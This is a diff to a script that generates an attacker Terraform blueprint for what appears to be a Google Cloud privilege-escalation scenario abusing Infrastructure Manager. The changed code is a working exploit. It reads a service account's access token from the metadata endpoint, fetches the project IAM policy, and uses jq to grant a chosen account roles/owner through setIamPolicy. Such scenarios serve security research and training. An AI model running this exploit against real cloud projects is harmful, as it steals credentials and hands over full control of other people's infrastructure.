@@ -228,46 +228,32 @@ echo ""
 # (preserving existing bindings via a base64-embedded python3 helper so HCL
 # heredoc indentation never mangles python whitespace), then setIamPolicy.
 #
-# The terraform{} block declares a GCS backend in the artifacts bucket per the
-# scenario design; IM also uses config.deployments.getState/updateState/getLock
-# (held by target_sa) for its own state locking.
+# Infrastructure Manager manages its own Terraform state and REJECTS a backend
+# block in the blueprint ("blueprint invalid: found backend config in main.tf:
+# expected none", confirmed on a live apply), so the generated main.tf declares
+# NO terraform/backend block. IM's state backend runs as target_sa and uses
+# config.deployments.getState/updateState/getLock for its own locking.
 echo -e "${YELLOW}Step 3: Building the attacker Terraform config (on-container setIamPolicy as target_sa)${NC}"
 
-# Python helper, base64-encoded so no indentation survives into the HCL heredoc.
-PY_SRC='import json, os
-policy = json.loads(os.environ["CURRENT_POLICY"])
-member = os.environ["NEW_MEMBER"]
-bindings = policy.setdefault("bindings", [])
-for b in bindings:
-    if b.get("role") == "roles/owner":
-        m = b.setdefault("members", [])
-        if member not in m:
-            m.append(member)
-        break
-else:
-    bindings.append({"role": "roles/owner", "members": [member]})
-print(json.dumps({"policy": policy}))'
-PY_B64=$(printf '%s' "$PY_SRC" | base64 | tr -d '\n')
+# The blueprint is a single null_resource whose local-exec runs inside the IM
+# Cloud Build container (authenticated as target_sa). It reads target_sa's token
+# from the GCE metadata endpoint, reads the current project IAM policy, appends
+# starting_sa to roles/owner (preserving all existing bindings + etag), then
+# setIamPolicy. Uses jq, which IS present in IM's config-sdk-tf runner image;
+# python3 and gcloud are NOT available in that image, so they must not be used.
+echo -e "${YELLOW}Step 3: Building the attacker Terraform config (on-container setIamPolicy as target_sa)${NC}"
 
-# Unquoted heredoc: ${PROJECT_ID}/${STARTING_SA_EMAIL}/${ARTIFACTS_BUCKET}/${PY_B64}
-# expand from bash; every \$ stays literal for the generated Terraform/shell.
+# Unquoted heredoc: ${PROJECT_ID}/${STARTING_SA_EMAIL} expand from bash now; every
+# \$ stays literal for the generated Terraform/shell (evaluated at IM apply time).
 cat > "$TF_DIR/main.tf" <<TFEOF
-terraform {
-  backend "gcs" {
-    bucket = "${ARTIFACTS_BUCKET}"
-    prefix = "tf-state"
-  }
-}
-
 resource "null_resource" "pl_im001_pwn" {
   provisioner "local-exec" {
     interpreter = ["/bin/bash", "-c"]
     command     = <<-EOT
       set -e
-      TOKEN=\$(curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" | python3 -c 'import sys, json; print(json.load(sys.stdin)["access_token"])')
+      TOKEN=\$(curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" | jq -r '.access_token')
       CURRENT_POLICY=\$(curl -s -X POST -H "Authorization: Bearer \$TOKEN" -H "Content-Type: application/json" "https://cloudresourcemanager.googleapis.com/v1/projects/${PROJECT_ID}:getIamPolicy")
-      printf '%s' "${PY_B64}" | base64 -d > /tmp/pl_im001.py
-      NEW_BODY=\$(CURRENT_POLICY="\$CURRENT_POLICY" NEW_MEMBER="serviceAccount:${STARTING_SA_EMAIL}" python3 /tmp/pl_im001.py)
+      NEW_BODY=\$(printf '%s' "\$CURRENT_POLICY" | jq --arg m "serviceAccount:${STARTING_SA_EMAIL}" '(.bindings // []) as \$b | (if any(\$b[]; .role == "roles/owner") then (\$b | map(if .role == "roles/owner" then (.members = ((.members // []) + [\$m] | unique)) else . end)) else (\$b + [{"role": "roles/owner", "members": [\$m]}]) end) as \$nb | .bindings = \$nb | {policy: .}')
       curl -s -X POST -H "Authorization: Bearer \$TOKEN" -H "Content-Type: application/json" -d "\$NEW_BODY" "https://cloudresourcemanager.googleapis.com/v1/projects/${PROJECT_ID}:setIamPolicy"
       echo "pl-im001: setIamPolicy call complete"
     EOT
